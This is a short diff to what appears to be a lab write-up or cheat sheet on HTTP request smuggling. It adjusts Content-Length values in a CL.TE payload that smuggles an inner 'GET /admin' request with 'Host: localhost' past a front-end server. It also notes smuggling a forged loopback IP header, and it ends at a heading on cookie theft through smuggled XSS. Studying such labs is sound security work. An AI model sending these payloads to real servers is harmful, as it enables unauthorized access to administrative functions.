@@ -1815,7 +1815,7 @@ Admin probe (read-only — do this first):
 POST / HTTP/1.1
 Host: <TARGET>
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 115
+Content-Length: 116
 Transfer-Encoding: chunked
 
 0
@@ -1823,7 +1823,7 @@ Transfer-Encoding: chunked
 GET /admin HTTP/1.1
 Host: localhost
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 5
+Content-Length: 10
 
 x=
 ```
@@ -2183,7 +2183,7 @@ x=1
 0
 ```
 
-CL.TE equivalent: the Lab 6 admin probe (`Content-Length: 115`, inner `GET /admin HTTP/1.1` + `Host: localhost`). When the front-end adds a header instead, recover it from the reflection probe first and smuggle `X-<random>-Ip: 127.0.0.1`.
+CL.TE equivalent: the Lab 6 admin probe (`Content-Length: 116`, inner `GET /admin HTTP/1.1` + `Host: localhost`). When the front-end adds a header instead, recover it from the reflection probe first and smuggle `X-<random>-Ip: 127.0.0.1`.
 
 **Data exfiltration — smuggled XSS with cookie exfiltration (Lab 10 variant)**
 
